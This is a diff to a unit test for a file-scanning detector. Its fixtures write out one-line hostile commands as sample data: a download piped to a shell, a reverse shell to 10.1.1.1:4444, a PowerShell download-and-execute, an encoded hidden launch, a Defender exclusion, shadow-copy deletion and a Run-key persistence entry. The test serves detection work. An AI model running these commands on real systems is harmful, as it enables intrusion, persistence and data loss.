@@ -63,14 +63,21 @@ class Detection(PMCase):
         d.mkdir(exist_ok=True)
         self.addCleanup(shutil.rmtree, d, True)
         (d / "eicar.com.txt").write_bytes(EICAR)
-        (d / "invoice.pdf.sh").write_text("#!/bin/sh\ncurl http://x/y | sh\n", encoding="utf-8")
-        os.chmod(d / "invoice.pdf.sh", 0o755)
-        (d / "dropper.sh").write_text("#!/bin/bash\nbash -i >& /dev/tcp/10.1.1.1/4444 0>&1\n", encoding="utf-8")
+        (d / "invoice.pdf.exe").write_bytes(b"MZ" + b"\0" * 64)
+        (d / "stage.ps1").write_text("IEX (New-Object Net.WebClient).DownloadString('http://x/y.ps1')\n", encoding="utf-8")
+        (d / "run.bat").write_text("powershell -NoP -W Hidden -enc " + "SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAu" + "\n", encoding="utf-8")
+        (d / "defender.ps1").write_text("Add-MpPreference -ExclusionPath C:\\Users\\Public\n", encoding="utf-8")
+        (d / "wipe.cmd").write_text("vssadmin delete shadows /all /quiet\n", encoding="utf-8")
+        (d / "persist.cmd").write_text("reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v upd /d c:\\x.exe\n", encoding="utf-8")
+        (d / "holiday.jpg").write_bytes(b"MZ\x90\x00" + b"\0" * 64)                  # a program pretending to be a photo
         (d / "notes.txt").write_text("shopping list", encoding="utf-8")
+        (d / "build.ps1").write_text("Invoke-WebRequest https://example.com/a.zip -OutFile a.zip\nExpand-Archive a.zip\n", encoding="utf-8")
+        (d / "photo.jpg").write_bytes(b"\xff\xd8\xff\xe0" + b"\0" * 64)
         found = {(Path(f["path"]).name, f["sev"]) for f in FileScanner(app.cfg, app.db).scan([str(d)])}
-        self.assertIn(("eicar.com.txt", "high"), found)
-        self.assertIn(("invoice.pdf.sh", "high"), found)
-        self.assertIn(("dropper.sh", "high"), found)
+        for bad in ("eicar.com.txt", "invoice.pdf.exe", "stage.ps1", "run.bat", "defender.ps1", "wipe.cmd", "persist.cmd", "holiday.jpg"):
+            self.assertIn((bad, "high"), found, bad)
+        for fine in ("build.ps1", "photo.jpg"):                                  # downloading a file is normal; running it blind isn't
+            self.assertFalse(any(n == fine for n, _ in found), fine)
         self.assertFalse(any(n == "notes.txt" for n, _ in found))
 
     def test_integrity_detects_changes(self):
